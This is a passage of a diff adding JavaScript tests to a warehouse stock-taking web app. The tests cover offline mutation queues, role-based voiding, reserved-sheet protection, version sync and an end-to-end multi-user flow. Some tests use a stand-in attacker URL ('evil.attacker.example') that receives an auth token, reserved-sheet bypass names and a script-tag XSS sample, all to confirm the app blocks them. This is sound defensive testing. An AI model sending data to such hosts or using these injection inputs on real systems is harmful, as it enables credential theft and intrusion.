+    const { ctx, ensureEl } = createAppSandbox({ fetch: mockFetch });
+    vm.runInContext(`
+      appState.config.cloudSyncUrl = 'https://script.google.com/macros/s/test123/exec';
+      appState.auth = { token: 'tok', username: 'budi', role: 'operator' };
+      appState.currentAccount = { id: 'a1', name: 'Gudang Test', sheetName: 'WH_TEST' };
+      appState.sessionId = 'SESS-BLIND-1';
+      appState.sessionDocConfig = { blindCount: true, cutOffAt: '2026-12-01T12:00:00Z' };
+      appState.rows = [{
+        'Material Code': 'BRG-1',
+        'Material Name': 'Baut Baja',
+        'Lokasi': 'RAK-1',
+        'Batch': '',
+        'Unit': 'Pcs',
+        stokMaster: 100,
+        stokSistem: 110,
+        stokFisik: '',
+        mutCount: 1,
+        mutSummary: '+10 masuk',
+        postCutOffCount: 0
+      }];
+    `, ctx);
+
+    const check = await vm.runInContext(`
+      (async () => {
+        await StoLedgerDB.enqueueMutation({
+          mutId: 'MUT-OFF-1',
+          periodId: 'PER-TEST',
+          sheetName: 'WH_TEST',
+          type: 'IN',
+          code: 'BRG-1',
+          name: 'Baut Baja',
+          toLokasi: 'RAK-1',
+          qty: 10,
+          createdBy: 'budi',
+          status: 'ACTIVE'
+        });
+        const pendingBefore = await StoLedgerDB.getPendingQueue('WH_TEST');
+        const flushRes = await flushPendingMutations('WH_TEST');
+        const pendingAfter = await StoLedgerDB.getPendingQueue('WH_TEST');
+
+        const canVoidOwn = canVoidMutationRecord({ createdBy: 'budi', status: 'ACTIVE' });
+        const canVoidOther = canVoidMutationRecord({ createdBy: 'andi', status: 'ACTIVE' });
+        appState.auth.role = 'admin';
+        const adminCanVoidOther = canVoidMutationRecord({ createdBy: 'andi', status: 'ACTIVE' });
+        appState.auth.role = 'operator';
+
+        const detailHtml = renderItemDetailPanel(0);
+        await openStockCardModal('BRG-1', '', 'RAK-1', { sheetName: 'WH_TEST', blind: true });
+        return {
+          pendingBefore: pendingBefore.length,
+          synced: flushRes.synced,
+          pendingAfter: pendingAfter.length,
+          canVoidOwn,
+          canVoidOther,
+          adminCanVoidOther,
+          detailHasBlindHint: detailHtml.includes('mode buta'),
+          detailLeaksMasterNum: detailHtml.includes('Master ERP:')
+        };
+      })()
+    `, ctx);
+
+    assert.strictEqual(check.pendingBefore, 1);
+    assert.strictEqual(check.synced, 1);
+    assert.strictEqual(check.pendingAfter, 0);
+    assert.strictEqual(check.canVoidOwn, true);
+    assert.strictEqual(check.canVoidOther, false);
+    assert.strictEqual(check.adminCanVoidOther, true);
+    assert.strictEqual(check.detailHasBlindHint, true);
+    assert.strictEqual(check.detailLeaksMasterNum, false);
+    assert.ok(ensureEl('modal-stock-card-body').innerHTML.includes('Mode Blind Count aktif'));
+  });
+
+  await test('api.js & app.js block untrusted cloudSyncUrl origins on startup, callApi, _runCloudSend & doLogout', async () => {
+    let fetchCalls = 0;
+    const mockFetch = async () => { fetchCalls++; return { ok: true, json: async () => ({ ok: true }) }; };
+    const { ctx, lsStore } = createAppSandbox({
+      fetch: mockFetch,
+      localStorage: {
+        sto_cloud_sync_url: 'https://evil.attacker.example/collect',
+        sto_auth_token: 'secret-tok',
+        sto_auth_username: 'admin',
+        sto_auth_role: 'admin'
+      }
+    });
+
+    const initialUrl = vm.runInContext(`appState.config.cloudSyncUrl`, ctx);
+    assert.notStrictEqual(initialUrl, 'https://evil.attacker.example/collect');
+    assert.strictEqual(lsStore.get('sto_cloud_sync_url'), undefined);
+
+    vm.runInContext(`appState.config.cloudSyncUrl = 'http://script.google.com/macros/s/insecure/exec';`, ctx);
+    const apiRes = await ctx.callApi('getMaster', { sheetName: 'Gudang_A' });
+    assert.strictEqual(apiRes.ok, false);
+    assert.strictEqual(fetchCalls, 0);
+
+    await assert.rejects(
+      () => ctx.fetchJsonTimeout('https://evil.attacker.example/hook', '{"token":"secret"}'),
+      /tidak diizinkan/
+    );
+    assert.strictEqual(fetchCalls, 0);
+
+    const queuedRes = await ctx.sendSessionQueued({ sessionId: 'S1', status: 'draft', sheetName: 'Gudang_A', dataJson: '[]' });
+    assert.strictEqual(queuedRes.ok, false);
+    assert.strictEqual(fetchCalls, 0);
+
+    ctx.confirmDialog = async () => 'ok';
+    await ctx.doLogout();
+    assert.strictEqual(fetchCalls, 0);
+  });
+
+  await test('dashStartCycleCountForSku drives real DOM IDs (#smp-search, radio[name=sampling-mode], #sampling-zone-filter)', async () => {
+    const { ctx, ensureEl } = createAppSandbox();
+    vm.runInContext(`
+      appState.accounts = [{ id: 'a1', name: 'Gudang Utama', sheetName: 'Gudang_Utama' }];
+      appState.currentAccount = { id: 'a1', name: 'Gudang Utama', sheetName: 'Gudang_Utama' };
+      appState.sessionId = 'S-ACTIVE-1';
+      appState.rows = [
+        { 'Material Code': 'SKU-77', 'Material Name': 'Valve', Batch: 'B1', Lokasi: 'RAK-C2', stokSistem: 12, stokFisik: '' }
+      ];
+      _dash.warehouseKey = 'Gudang_Utama';
+    `, ctx);
+    await ctx.dashStartCycleCountForSku('SKU-77', 'Gudang_Utama');
+    assert.strictEqual(ensureEl('smp-search').value, 'SKU-77');
+
+    // Now test inactive session branch -> Zone Cycle Count prefill from master + ledger mutations
+    vm.runInContext(`
+      appState.rows = [];
+      appState.sessionId = null;
+      _dash.mutMasterRows = [{ 'Material Code': 'SKU-88', Lokasi: 'RAK-A1' }];
+      _dash.mutations = [{ mutId: 'M1', code: 'SKU-88', type: 'MOVE', fromLokasi: 'RAK-A1', toLokasi: 'RAK-B9', qty: 2, status: 'ACTIVE' }];
+      _dash.mutProjection = null;
+    `, ctx);
+    await ctx.dashStartCycleCountForSku('SKU-88', 'Gudang_Utama');
+    assert.strictEqual(ensureEl('__sampling_mode_zone__').checked, true);
+    assert.strictEqual(ensureEl('sampling-zone-filter').value, 'RAK-A1, RAK-B9');
+    if (typeof ctx.stopSamplingVisibilityRefresh === 'function') ctx.stopSamplingVisibilityRefresh();
+    if (typeof ctx.stopHomeLivePoll === 'function') ctx.stopHomeLivePoll();
+  });
+
+  await test('Code.gs blocks reserved system sheets and projects daily ledger into Sesi Bersama baseline & fallback', () => {
+    function makeMockSpreadsheet(initialSheets) {
+      const sheets = new Map();
+      function makeSheet(name, rows) {
+        const data = rows.map(r => r.slice());
+        return {
+          getName: () => name,
+          getLastRow: () => data.length,
+          getLastColumn: () => data.reduce((m, r) => Math.max(m, r.length), 0),
+          getMaxRows: () => Math.max(100, data.length),
+          getMaxColumns: () => Math.max(26, data.reduce((m, r) => Math.max(m, r.length), 0)),
+          appendRow: (row) => { data.push(row.slice()); },
+          setColumnWidth: () => {},
+          setFrozenRows: () => {},
+          getDataRange: () => ({ getValues: () => data.map(r => r.slice()) }),
+          getRange: (r1, c1, nr, nc) => ({
+            getValues: () => {
+              const out = [];
+              for (let r = 0; r < nr; r++) {
+                const row = data[r1 - 1 + r] || [];
+                const sl = [];
+                for (let c = 0; c < nc; c++) sl.push(row[c1 - 1 + c] !== undefined ? row[c1 - 1 + c] : '');
+                out.push(sl);
+              }
+              return out;
+            },
+            setValues: (vals) => {
+              for (let r = 0; r < vals.length; r++) {
+                const ri = r1 - 1 + r;
+                while (data.length <= ri) data.push([]);
+                for (let c = 0; c < vals[r].length; c++) data[ri][c1 - 1 + c] = vals[r][c];
+              }
+            },
+            setValue: (v) => {
+              const ri = r1 - 1;
+              while (data.length <= ri) data.push([]);
+              data[ri][c1 - 1] = v;
+            },
+            setNumberFormat: () => {},
+            setBackground: () => {},
+            setFontColor: () => {},
+            setFontWeight: () => {},
+            setHorizontalAlignment: () => {},
+            setVerticalAlignment: () => {},
+            setWrap: () => {},
+            setWrapStrategy: () => {},
+            setBorder: () => {},
+            clearContent: () => {},
+            clearFormat: () => {}
+          })
+        };
+      }
+      Object.entries(initialSheets).forEach(([k, v]) => sheets.set(k, makeSheet(k, v)));
+      return {
+        getSpreadsheetTimeZone: () => 'Asia/Jakarta',
+        getSheets: () => [...sheets.values()],
+        getSheetByName: (n) => sheets.get(n) || null,
+        insertSheet: (n) => { const s = makeSheet(n, []); sheets.set(n, s); return s; }
+      };
+    }
+
+    const cacheStore = new Map();
+    const propsStore = new Map();
+    let seqUuid = 0;
+    const ssMock = makeMockSpreadsheet({
+      _Users: [['username', 'passwordHash', 'salt', 'role', 'active', 'createdAt'], ['admin', 'h', 's', 'admin', true, '2026-01-01']],
+      _Periods: [['periodId', 'sheetName', 'status', 'openedAt', 'openedBy', 'closedAt', 'closedBy', 'closeReason'], ['PRD-202612-01', 'Gudang_A', 'OPEN', '2026-12-01T00:00:00Z', 'admin', '', '', '']],
+      _Mutasi: [
+        ['mutId', 'periodId', 'sheetName', 'type', 'code', 'name', 'spek', 'unit', 'kategori', 'batch', 'fromLokasi', 'toLokasi', 'qty', 'refNo', 'reason', 'note', 'status', 'createdAt', 'createdBy', 'effectiveAt', 'voidedAt', 'voidedBy', 'voidReason'],
+        ['MUT-0001-AAA', 'PRD-202612-01', 'Gudang_A', 'IN', 'MAT-1', 'Baut', '', 'Pcs', 'Fastener', 'B1', '', 'RAK-1', 5, '', '', '', 'ACTIVE', '2026-12-02T08:00:00Z', 'budi', '2026-12-02T08:00:00Z', '', '', ''],
+        ['MUT-0002-BBB', 'PRD-202612-01', 'Gudang_A', 'MOVE', 'MAT-1', 'Baut', '', 'Pcs', 'Fastener', 'B1', 'RAK-1', 'RAK-NEW', 4, '', '', '', 'ACTIVE', '2026-12-02T09:00:00Z', 'budi', '2026-12-02T09:00:00Z', '', '', ''],
+        ['MUT-0003-VOID', 'PRD-202612-01', 'Gudang_A', 'OUT', 'MAT-1', 'Baut', '', 'Pcs', 'Fastener', 'B1', 'RAK-1', '', 99, '', '', '', 'VOID', '2026-12-02T09:30:00Z', 'budi', '2026-12-02T09:30:00Z', '2026-12-02T09:35:00Z', 'budi', 'salah']
+      ],
+      Gudang_A: [
+        ['Material Code', 'Material Name', 'Spesifikasi', 'Kategori', 'Tanggal Kedatangan', 'Batch', 'Lokasi', 'Stok Inventory', 'Unit', 'Supplier'],
+        ['MAT-1', 'Baut', 'M8', 'Fastener', '2026-11-01', 'B1', 'RAK-1', 10, 'Pcs', 'PT A']
+      ]
+    });
+
+    const gasCtx = vm.createContext({
+      console, Date, Math, Number, String, Boolean, Array, Object, JSON, RegExp, Error, isFinite, isNaN,
+      Utilities: {
+        getUuid: () => 'uuid-' + (++seqUuid),
+        formatDate: (d) => new Date(d).toISOString().slice(0, 10)
+      },
+      SpreadsheetApp: {
+        getActiveSpreadsheet: () => ssMock,
+        WrapStrategy: { CLIP: 'CLIP' },
+        BorderStyle: { SOLID: 'SOLID' }
+      },
+      CacheService: {
+        getScriptCache: () => ({
+          get: (k) => (cacheStore.has(k) ? cacheStore.get(k) : null),
+          put: (k, v) => cacheStore.set(k, String(v)),
+          remove: (k) => cacheStore.delete(k)
+        })
+      },
+      PropertiesService: {
+        getScriptProperties: () => ({
+          getProperty: (k) => (propsStore.has(k) ? propsStore.get(k) : null),
+          setProperty: (k, v) => propsStore.set(k, String(v))
+        })
+      }
+    });
+
+    vm.runInContext(readRel('Code.gs'), gasCtx, { filename: 'Code.gs' });
+    const authAdmin = { username: 'admin', role: 'admin' };
+
+    // 1. Reserved sheet access bypass must be rejected across handlers (including safeSheetName('[Users') -> '_Users')
+    ['_Users', '_Tokens', '[Users', '*Sessions', '_Mutasi'].forEach(target => {
+      assert.strictEqual(gasCtx.handleGetMaster({ sheetName: target }).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleGetMasterMeta({ sheetName: target }).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleCreateAccount({ sheetName: target }, authAdmin).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleUpsertMaster({ sheetName: target, rows: [{ 'Material Code': 'X', 'Material Name': 'X', Lokasi: 'R1', Unit: 'Pcs', 'Stok Inventory': 1 }] }, authAdmin).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleSaveSession({ sheetName: target, dataJson: '[]' }, authAdmin).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleSharedStart({ sheetName: target }, authAdmin).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleSharedList({ sheetName: target }).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleListPeriods({ sheetName: target }).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleClosePeriod({ sheetName: target }, authAdmin).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handlePushMutations({ sheetName: target, entries: [] }, authAdmin).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleListMutations({ sheetName: target }).code, 'FORBIDDEN');
+      assert.strictEqual(gasCtx.handleGetMutationSummary({ sheetName: target }).code, 'FORBIDDEN');
+    });
+
+    // 2. handleSharedStart projects active-period mutations into baseline & preserves them across loadSession + fallback
+    const started = gasCtx.handleSharedStart({ sheetName: 'Gudang_A' }, authAdmin);
+    assert.strictEqual(started.ok, true);
+    assert.strictEqual(started.docConfig.periodId, 'PRD-202612-01');
+    assert.strictEqual(started.docConfig.hasBaseline, true);
+
+    const loaded = gasCtx.handleLoadSession({ sessionId: started.sessionId });
+    assert.strictEqual(loaded.ok, true);
+    const rRak1 = loaded.rows.find(r => r['Material Code'] === 'MAT-1' && r['Lokasi'] === 'RAK-1');
+    const rRakNew = loaded.rows.find(r => r['Material Code'] === 'MAT-1' && r['Lokasi'] === 'RAK-NEW');
+    assert.ok(rRak1 && rRakNew);
+    assert.strictEqual(rRak1.stokMaster, 10);
+    assert.strictEqual(rRak1.stokSistem, 11); // 10 + 5 IN - 4 MOVE
+    assert.strictEqual(rRakNew.stokSistem, 4); // +4 MOVE_IN
+    assert.strictEqual(rRakNew.fromLedger, true);
+
+    // Fallback when baseline is null (large master mode) must also project active-period mutations
+    const fallbackRows = gasCtx.shBuildAuthoritativeRows('Gudang_A', started.sessionId, 2, null, started.docConfig);
+    const fbRak1 = fallbackRows.find(r => r['Material Code'] === 'MAT-1' && r['Lokasi'] === 'RAK-1');
+    const fbRakNew = fallbackRows.find(r => r['Material Code'] === 'MAT-1' && r['Lokasi'] === 'RAK-NEW');
+    assert.strictEqual(fbRak1.stokSistem, 11);
+    assert.strictEqual(fbRakNew.stokSistem, 4);
+  });
+
+  // ====== TEST 18: PWA, VERSION SYNC, STATIC ASSET COMPLETENESS & EXPORT SYMBOLS ======
+  await test('PWA assets, version sync (5.2.0), sw.js APP_SHELL, and PDF/Excel export functions exist & match', () => {
+    const pkg = JSON.parse(readRel('package.json'));
+    const html = readRel('index.html');
+    const swSrc = readRel('sw.js');
+    assert.strictEqual(pkg.version, '5.2.0');
+    const manifest = JSON.parse(readRel('manifest.json'));
+    const { ctx } = createAppSandbox();
+
+    const appVer = vm.runInContext('APP_VERSION', ctx);
+    const aboutMatch = html.match(/id="about-app-version"[^>]*>([^<]+)</);
+    const swCacheMatch = swSrc.match(/const\s+CACHE_NAME\s*=\s*'sto-app-v([^']+)'/);
+    assert.ok(aboutMatch, 'Missing #about-app-version in index.html');
+    assert.ok(swCacheMatch, 'Missing CACHE_NAME sto-app-v... in sw.js');
+    assert.strictEqual(pkg.version, appVer);
+    assert.strictEqual(aboutMatch[1].trim(), appVer);
+    assert.strictEqual(swCacheMatch[1].trim(), appVer);
+
+    // Every APP_SHELL entry in sw.js exists on disk
+    const shellBlock = swSrc.match(/const\s+APP_SHELL\s*=\s*\[([\s\S]*?)\];/);
+    assert.ok(shellBlock, 'Missing APP_SHELL array in sw.js');
+    const shellEntries = [...shellBlock[1].matchAll(/'([^']+)'/g)].map(m => m[1]);
+    assert.ok(shellEntries.length >= 20);
+    for (const entry of shellEntries) {
+      const rel = entry === './' ? 'index.html' : entry.replace(/^\.\//, '');
+      assert.ok(fs.existsSync(path.join(ROOT, rel)), `Missing APP_SHELL file on disk: ${rel}`);
+    }
+
+    // Every icon in manifest.json exists on disk
+    for (const ic of (manifest.icons || [])) {
+      const rel = String(ic.src || '').replace(/^\//, '');
+      assert.ok(fs.existsSync(path.join(ROOT, rel)), `Missing manifest icon: ${rel}`);
+    }
+
+    // Offline page references valid stylesheet & icon
+    const offlineHtml = readRel('offline.html');
+    assert.ok(offlineHtml.includes('styles/app.css'));
+    assert.ok(offlineHtml.includes('icon.svg'));
+
+    // Critical PDF & Excel export functions are loaded and callable
+    ['exportPdf', 'exportExcel', 'exportErpReconciliationExcel', 'dashExportPdf', 'dashExportExcel', 'dashExportReconcile'].forEach(fn => {
+      assert.strictEqual(vm.runInContext(`typeof ${fn}`, ctx), 'function', `Expected global function ${fn}`);
+    });
+  });
+
+  // ====== TEST 19: FULL-STACK E2E FLOW (FRONTEND VM + DOM + IDB <-> LIVE CODE.GS DOPOST) ======
+  await test('End-to-End Multi-User Business Flow: Auth/RBAC, Importer, Mutasi+Void, Solo+PDF/Excel, Sesi Bersama+STALE, Dashboard & Close Period', async () => {
+    function createStatefulGasBackend() {
+      const sheets = new Map();
+      function makeSheet(name, rows = []) {
+        const data = rows.map(r => r.slice());
+        const obj = {
+          getName: () => name,
+          getLastRow: () => data.length,
+          getLastColumn: () => data.reduce((m, r) => Math.max(m, r.length), 0),
+          getMaxRows: () => Math.max(100, data.length),
+          getMaxColumns: () => Math.max(64, data.reduce((m, r) => Math.max(m, r.length), 0)),
+          appendRow: (row) => { data.push(row.slice()); },
+          deleteRow: (rowNum) => { if (rowNum >= 1 && rowNum <= data.length) data.splice(rowNum - 1, 1); },
+          setColumnWidth: () => {},
+          setFrozenRows: () => {},
+          setFrozenColumns: () => {},
+          insertColumnsAfter: () => {},
+          autoResizeColumn: () => {},
+          getColumnWidth: () => 120,
+          setTabColor: () => {},
+          getFilter: () => null,
+          getDataRange: () => ({ getValues: () => data.map(r => r.slice()) }),
+          getRange: (r1, c1, nr = 1, nc = 1) => {
+            const rng = {
+              getValue: () => {
+                const row = data[r1 - 1] || [];
+                return row[c1 - 1] !== undefined ? row[c1 - 1] : '';
+              },
+              getValues: () => {
+                const out = [];
+                for (let r = 0; r < nr; r++) {
+                  const row = data[r1 - 1 + r] || [];
+                  const sl = [];
+                  for (let c = 0; c < nc; c++) sl.push(row[c1 - 1 + c] !== undefined ? row[c1 - 1 + c] : '');
+                  out.push(sl);
+                }
+                return out;
+              },
+              setValues: (vals) => {
+                for (let r = 0; r < vals.length; r++) {
+                  const ri = r1 - 1 + r;
+                  while (data.length <= ri) data.push([]);
+                  for (let c = 0; c < vals[r].length; c++) data[ri][c1 - 1 + c] = vals[r][c];
+                }
+                return rng;
+              },
+              setValue: (v) => {
+                const ri = r1 - 1;
+                while (data.length <= ri) data.push([]);
+                data[ri][c1 - 1] = v;
+                return rng;
+              },
+              clearContent: () => {
+                for (let r = 0; r < nr; r++) {
+                  const ri = r1 - 1 + r;
+                  if (data[ri]) for (let c = 0; c < nc; c++) data[ri][c1 - 1 + c] = '';
+                }
+                return rng;
+              },
+              clearFormat: () => rng,
+              createFilter: () => ({ remove: () => {} }),
+              setNumberFormat: () => rng,
+              setBackground: () => rng,
+              setBackgrounds: () => rng,
+              setFontColor: () => rng,
+              setFontColors: () => rng,
+              setFontWeight: () => rng,
+              setFontWeights: () => rng,
+              setHorizontalAlignment: () => rng,
+              setVerticalAlignment: () => rng,
+              setWrap: () => rng,
+              setWrapStrategy: () => rng,
+              setBorder: () => rng
+            };
+            return rng;
+          }
+        };
+        return obj;
+      }
+
+      const ss = {
+        getSpreadsheetTimeZone: () => 'Asia/Jakarta',
+        getSheets: () => [...sheets.values()],
+        getSheetByName: (n) => sheets.get(n) || null,
+        insertSheet: (n) => { const s = makeSheet(n, []); sheets.set(n, s); return s; },
+        setActiveSheet: () => {},
+        moveActiveSheet: () => {}
+      };
+
+      const cacheStore = new Map();
+      const propsStore = new Map();
+      let uuidSeq = 0;
+
+      const gasCtx = vm.createContext({
+        console, Date, Math, Number, String, Boolean, Array, Object, JSON, RegExp, Error, isFinite, isNaN,
+        Logger: { log: () => {} },
+        ContentService: {
+          MimeType: { JSON: 'JSON' },
+          createTextOutput: (txt) => ({
+            _txt: txt,
+            setMimeType() { return this; },
+            getContent() { return this._txt; }
+          })
+        },
+        Utilities: {
+          DigestAlgorithm: { SHA_256: 'SHA_256' },
+          getUuid: () => 'u-' + (++uuidSeq) + '-' + crypto.randomBytes(6).toString('hex'),
+          formatDate: (d) => new Date(d).toISOString().slice(0, 19).replace('T', ' '),
+          computeDigest: (_alg, str) => {
+            const buf = crypto.createHash('sha256').update(String(str)).digest();
+            return [...buf].map(b => (b > 127 ? b - 256 : b));
+          }
+        },
+        LockService: {
+          getScriptLock: () => ({
+            waitLock: () => {},
+            tryLock: () => true,
+            releaseLock: () => {}
+          })
+        },
+        SpreadsheetApp: {
+          getActiveSpreadsheet: () => ss,
+          WrapStrategy: { CLIP: 'CLIP' },
+          BorderStyle: { SOLID: 'SOLID' }
+        },
+        CacheService: {
+          getScriptCache: () => ({
+            get: (k) => (cacheStore.has(k) ? cacheStore.get(k) : null),
+            getAll: (arr) => {
+              const res = {};
+              (arr || []).forEach(k => { if (cacheStore.has(k)) res[k] = cacheStore.get(k); });
+              return res;
+            },
+            put: (k, v) => cacheStore.set(k, String(v)),
+            putAll: (obj) => { Object.keys(obj || {}).forEach(k => cacheStore.set(k, String(obj[k]))); },
+            remove: (k) => cacheStore.delete(k),
+            removeAll: (arr) => (arr || []).forEach(k => cacheStore.delete(k))
+          })
+        },
+        PropertiesService: {
+          getScriptProperties: () => ({
+            getProperty: (k) => (propsStore.has(k) ? propsStore.get(k) : null),
+            setProperty: (k, v) => propsStore.set(k, String(v))
+          })
+        }
+      });
+
+      vm.runInContext(readRel('Code.gs'), gasCtx, { filename: 'Code.gs' });
+      // Seed Admin & Operator accounts cleanly using lexical constants + real hashPw inside gasCtx
+      vm.runInContext(`
+        (function () {
+          const usersSh = getOrCreateSheet(USERS_SHEET, USER_HEADERS);
+          const sAdmin = genSalt();
+          const sOp = genSalt();
+          usersSh.appendRow(['admin', hashPw('Admin#2026', sAdmin), sAdmin, 'admin', true, new Date().toISOString()]);
+          usersSh.appendRow(['budi', hashPw('Budi#2026', sOp), sOp, 'operator', true, new Date().toISOString()]);
+        })();
+      `, gasCtx);
+      return { gasCtx, ss };
+    }
+
+    const { gasCtx, ss } = createStatefulGasBackend();
+    const gasFetch = async (_url, init) => {
+      const out = gasCtx.doPost({ postData: { contents: init.body } });
+      return {
+        ok: true,
+        status: 200,
+        json: async () => JSON.parse(out.getContent())
+      };
+    };
+
+    function attachMockExportLibs(ctx) {
+      const pdfSaves = [];
+      const xlsxSaves = [];
+      ctx.jspdf = {
+        jsPDF: function JsPdfMock() {
+          const pages = [[]];
+          let curPage = 0;
+          return {
+            internal: { pageSize: { getWidth: () => 297, getHeight: () => 210 } },
+            setFont() {},
+            setFontSize() {},
+            setTextColor() {},
+            setFillColor() {},
+            setDrawColor() {},
+            rect() {},
+            roundedRect() {},
+            line() {},
+            getTextWidth: (s) => String(s || '').length * 1.6,
+            text(txt, x, y) { pages[curPage].push({ txt: String(txt), x, y }); },
+            addPage() { pages.push([]); curPage = pages.length - 1; },
+            getNumberOfPages: () => pages.length,
+            setPage(p) { curPage = Math.max(0, p - 1); },
+            save(filename) { pdfSaves.push({ filename, pages }); }
+          };
+        }
+      };
+      ctx.XLSX = {
+        utils: {
+          book_new: () => ({ SheetNames: [], Sheets: {} }),
+          aoa_to_sheet: (aoa) => ({ aoa }),
+          book_append_sheet: (wb, ws, name) => { wb.SheetNames.push(name); wb.Sheets[name] = ws; }
+        },
+        writeFile: (wb, filename) => { xlsxSaves.push({ filename, wb }); }
+      };
+      return { pdfSaves, xlsxSaves };
+    }
+
+    // Spin up 2 real client device sandboxes (Admin + Operator B)
+    const devAdmin = createAppSandbox({ fetch: gasFetch });
+    const devOpB = createAppSandbox({ fetch: gasFetch });
+    const adminExports = attachMockExportLibs(devAdmin.ctx);
+
+    const GAS_URL = 'https://script.google.com/macros/s/e2e-test/exec';
+    [devAdmin, devOpB].forEach(d => {
+      vm.runInContext(`
+        appState.config.cloudSyncUrl = '${GAS_URL}';
+        initAppAfterLogin = function () { loadConfig(); };
+      `, d.ctx);
+      d.ctx.confirmDialog = async () => 'ok';
+    });
+
+    // 1. Login + RBAC verification
+    devAdmin.ensureEl('login-username').value = 'admin';
+    devAdmin.ensureEl('login-password').value = 'WRONG';
+    await devAdmin.ctx.doLogin();
+    assert.strictEqual(vm.runInContext('appState.auth.token', devAdmin.ctx), '');
+
+    devAdmin.ensureEl('login-username').value = 'admin';
+    devAdmin.ensureEl('login-password').value = 'Admin#2026';
+    await devAdmin.ctx.doLogin();
+    assert.ok(vm.runInContext('appState.auth.token', devAdmin.ctx));
+    assert.strictEqual(vm.runInContext('appState.auth.role', devAdmin.ctx), 'admin');
+
+    devOpB.ensureEl('login-username').value = 'budi';
+    devOpB.ensureEl('login-password').value = 'Budi#2026';
+    await devOpB.ctx.doLogin();
+    assert.strictEqual(vm.runInContext('appState.auth.role', devOpB.ctx), 'operator');
+
+    // Operator cannot call admin-only actions
+    const rbacDeny = await devOpB.ctx.callApi('createAccount', { sheetName: 'Illegal_Wh' });
+    assert.strictEqual(rbacDeny.ok, false);
+    assert.strictEqual(rbacDeny.code, 'FORBIDDEN');
+
+    // 2. Admin creates Warehouse + Uploads Smart Excel Master -> Period auto-opened
+    const createAccRes = await devAdmin.ctx.callApi('createAccount', { sheetName: 'Gudang_E2E' });
+    assert.strictEqual(createAccRes.ok, true);
+    vm.runInContext(`
+      appState.accounts = [{ id: 'e2e1', name: 'Gudang E2E', sheetName: 'Gudang_E2E' }];
+      appState.currentAccount = appState.accounts[0];
+      appState.excelData = [
+        { 'Material Code': 'MAT-01', 'Material Name': 'Baut <script>x</script> M8', 'Spesifikasi': 'Stainless', 'Kategori': 'Fastener', 'Tanggal Kedatangan': '2026-01-10', 'Batch': 'B1', 'Lokasi': 'RAK-1', 'Stok Inventory': 10, 'Unit': 'Pcs', 'Supplier': 'PT Alpha' },
+        { 'Material Code': 'MAT-02', 'Material Name': 'Mur M8', 'Spesifikasi': 'Galvanis', 'Kategori': 'Fastener', 'Tanggal Kedatangan': '2026-10-01', 'Batch': 'B2', 'Lokasi': 'RAK-2', 'Stok Inventory': 20, 'Unit': 'Pcs', 'Supplier': 'PT Beta' }
+      ];
+    `, devAdmin.ctx);
+    devAdmin.ctx.confirmDialog = async () => 'ok';
+    await devAdmin.ctx.confirmAndUploadExcel();
+    const fetchedMaster = await devAdmin.ctx.fetchAllMasterRows('Gudang_E2E');
+    assert.strictEqual(fetchedMaster.ok, true);
+    assert.strictEqual(fetchedMaster.rows.length, 2);
+
+    // 3. Offline Buku Mutasi Harian -> Queue -> Flush to Code.gs -> Void Ownership Check -> Kartu Stok DOM
+    vm.runInContext(`
+      appState.currentAccount = { id: 'e2e1', name: 'Gudang E2E', sheetName: 'Gudang_E2E' };
+      navigator.onLine = false;
+    `, devAdmin.ctx);
+    await devAdmin.ctx.enterMutasiPage();
+    vm.runInContext(`
+      _mutState.formType = 'IN';
+      _mutState.code = 'MAT-01';
+      _mutState.name = 'Baut <script>x</script> M8';
+      _mutState.batch = 'B1';
+      _mutState.toLokasi = 'RAK-1';
+      _mutState.qty = '6';
+    `, devAdmin.ctx);
+    await devAdmin.ctx.submitMutasiForm();
+
+    vm.runInContext(`
+      _mutState.formType = 'MOVE';
+      _mutState.code = 'MAT-01';
+      _mutState.batch = 'B1';
+      _mutState.fromLokasi = 'RAK-1';
+      _mutState.toLokasi = 'RAK-9';
+      _mutState.qty = '4';
+    `, devAdmin.ctx);
+    await devAdmin.ctx.submitMutasiForm();
+
+    vm.runInContext(`
+      _mutState.formType = 'OUT';
+      _mutState.code = 'MAT-01';
+      _mutState.batch = 'B1';
+      _mutState.fromLokasi = 'RAK-1';
+      _mutState.qty = '2';
+    `, devAdmin.ctx);
+    await devAdmin.ctx.submitMutasiForm();
+
+    // Still offline -> 3 queued locally
+    const mutPendingOff = await vm.runInContext(`StoLedgerDB.getPendingQueue('Gudang_E2E')`, devAdmin.ctx);
+    assert.strictEqual(mutPendingOff.length, 3);
+
+    // Reconnect & flush
+    vm.runInContext(`navigator.onLine = true;`, devAdmin.ctx);
+    const flMut = await devAdmin.ctx.flushPendingMutations('Gudang_E2E');
+    assert.strictEqual(flMut.synced, 3);
+    const listedMuts = await devAdmin.ctx.callApi('listMutations', { sheetName: 'Gudang_E2E' });
+    assert.strictEqual(listedMuts.ok, true);
+    assert.strictEqual(listedMuts.mutations.length, 3);
+
+    // Operator budi CANNOT void Admin's mutation; Admin CAN void mistaken OUT mutation -> net = +6 -4 = +2 (projected RAK-1 = 12, RAK-9 = 4)
+    const outMut = listedMuts.mutations.find(m => m.type === 'OUT');
+    const voidOpDeny = await devOpB.ctx.callApi('voidMutation', { mutId: outMut.mutId, reason: 'coba' });
+    assert.strictEqual(voidOpDeny.ok, false);
+    assert.strictEqual(voidOpDeny.code, 'FORBIDDEN');
+    const voidAdminOk = await devAdmin.ctx.callApi('voidMutation', { mutId: outMut.mutId, reason: 'batal salah' });
+    assert.strictEqual(voidAdminOk.ok, true);
+
+    // Kartu Stok modal renders Master ERP (10), Net Mutasi (+2), Proyeksi (12), and escapes XSS payload
+    await devAdmin.ctx.openStockCardModal('MAT-01', 'B1', 'RAK-1', { sheetName: 'Gudang_E2E' });
+    const scHtml = devAdmin.ensureEl('modal-stock-card-body').innerHTML;
+    assert.ok(scHtml.includes('&lt;script&gt;x&lt;/script&gt;'), 'Material Name must be XSS escaped in Stock Card');
+    assert.ok(!scHtml.includes('<script>x</script>'), 'Unescaped script tag in Stock Card');
+    assert.ok(scHtml.includes('12'), 'Projected qty 12 expected in Stock Card');
+
